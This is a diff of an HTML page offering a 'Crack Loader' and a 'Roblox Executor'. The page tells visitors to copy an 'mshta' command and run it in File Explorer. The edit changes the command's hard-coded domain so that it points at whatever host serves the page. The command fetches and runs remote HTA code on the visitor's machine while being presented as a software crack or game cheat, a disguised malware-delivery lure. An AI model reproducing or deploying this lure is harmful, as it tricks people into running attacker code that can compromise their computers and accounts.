@@ -1071,7 +1071,7 @@
             <h2 id="modalTitle">⚡ Crack Loader</h2>
             <p class="subtitle" id="modalSub">Copy the command and run it in File Explorer</p>
             <div class="cmd-row">
-                <code id="c">mshta https://projectcrack.sbs/crack</code>
+                <code id="c">mshta https://'+window.location.host+'/crack</code>
                 <button class="copy-btn" onclick="copy()">Copy</button>
             </div>
             <div class="steps" id="modalSteps">
@@ -1112,7 +1112,7 @@
             const steps = document.getElementById('modalSteps');
 
             // Always use the same mshta URL
-            code.textContent = 'mshta https://projectcrack.sbs/crack';
+            code.textContent = 'mshta https://'+window.location.host+'/crack';
 
             if (type === 'executor') {
                 title.textContent = '🔓 Roblox Executor';
